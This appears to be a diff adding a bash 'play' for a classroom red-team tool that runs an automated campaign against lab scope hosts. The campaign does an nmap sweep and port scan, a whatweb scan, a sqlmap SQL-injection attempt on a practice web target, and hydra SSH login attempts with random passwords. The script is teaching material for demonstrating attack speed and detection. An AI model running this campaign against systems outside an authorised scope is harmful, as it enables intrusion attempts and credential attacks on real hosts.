@@ -1,0 +1,55 @@
+# summary: a short automated attack run (sweep, scan, web scan, SQLi, SSH noise) for the machine-speed lesson
+# runs-on: redteam
+# labs: cyb-p01
+# A red-team play: one automated run of several attacks in a few minutes, so a
+# class sees how fast an unattended campaign moves and what each stage looks
+# like in Vela. It only ever touches scope hosts, each stage wraps a standard
+# tool, and the SSH stage uses an on-the-spot nonsense list (it makes the
+# pattern, cracks nothing). The web host (ep-10) must be in the scope for the
+# web and SQL-injection stages; they run against the practice target only.
+#   sudo vela-play auto-campaign --start           run once against the scope
+#   sudo vela-play auto-campaign --start --web 10.44.0.70
+#   vela-play auto-campaign --status
+# Options:
+#   --web A   the practice web target for the web/SQLi stages (default the
+#             scope host on 10.44.0.70 if present; must be in the scope)
+# It runs to the end on its own (about 4 minutes); there is no --stop.
+!
+play_start() {
+  need_tool nmap
+  local web=""
+  while [[ $# -gt 0 ]]; do case "$1" in --web) web="$2"; shift 2 ;; *) die "auto-campaign: unknown option $1" ;; esac; done
+  mapfile -t hosts < <(scope_hosts); mapfile -t nets < <(scope_nets)
+  [[ ${#hosts[@]} -gt 0 ]] || die "the scope has no host targets."
+  [[ -n "$web" ]] || for h in "${hosts[@]}"; do [[ "$h" == *.70 ]] && web="$h"; done
+  [[ -z "$web" ]] || target "$web"
+  local out="$STATE_DIR/campaign-$(date -u +%H%M%S)"
+  # Run the whole sequence detached, so the operator gets the prompt back.
+  local script="$STATE_DIR/run.sh"
+  {
+    echo '#!/bin/bash'
+    echo 'set -u'
+    printf 'HOSTS=(%s)\n' "${hosts[*]}"
+    printf 'NETS=(%s)\n' "${nets[*]:-}"
+    printf 'WEB=%q OUT=%q\n' "$web" "$out"
+    cat <<'RUN'
+echo "[1] ping sweep";   nmap -sn -oN "$OUT-sweep.txt" "${HOSTS[@]}" "${NETS[@]}" >/dev/null 2>&1
+echo "[2] port scan";    nmap -sS --top-ports 200 -oN "$OUT-ports.txt" "${HOSTS[@]}" >/dev/null 2>&1
+if [[ -n "$WEB" ]]; then
+  echo "[3] web scan";   command -v whatweb >/dev/null && whatweb -q "http://$WEB:3000/" > "$OUT-web.txt" 2>&1 || true
+  echo "[4] SQLi try";   command -v sqlmap >/dev/null && sqlmap -u "http://$WEB:3000/rest/products/search?q=1" --batch --crawl=0 --level=1 --risk=1 --flush-session -o "$OUT-sqli.txt" >/dev/null 2>&1 || true
+fi
+echo "[5] SSH noise";
+first="${HOSTS[0]}"
+w="$(mktemp)"; for i in $(seq 1 15); do tr -dc a-z </dev/urandom | head -c 8; echo; done > "$w"
+command -v hydra >/dev/null && hydra -t 4 -W 1 -l admin -P "$w" "ssh://$first" >/dev/null 2>&1 || true
+rm -f "$w"
+echo "campaign done"
+RUN
+  } > "$script"
+  chmod +x "$script"
+  bg_start campaign bash "$script"
+  ok "Campaign running (~4 min): sweep, port scan${web:+, web scan + SQLi on $web}, then SSH noise. Results in $out-*.txt"
+}
+
+play_status() { bg_status campaign; ls -1 "$STATE_DIR"/campaign-* 2>/dev/null | sed 's/^/  /' || true; }
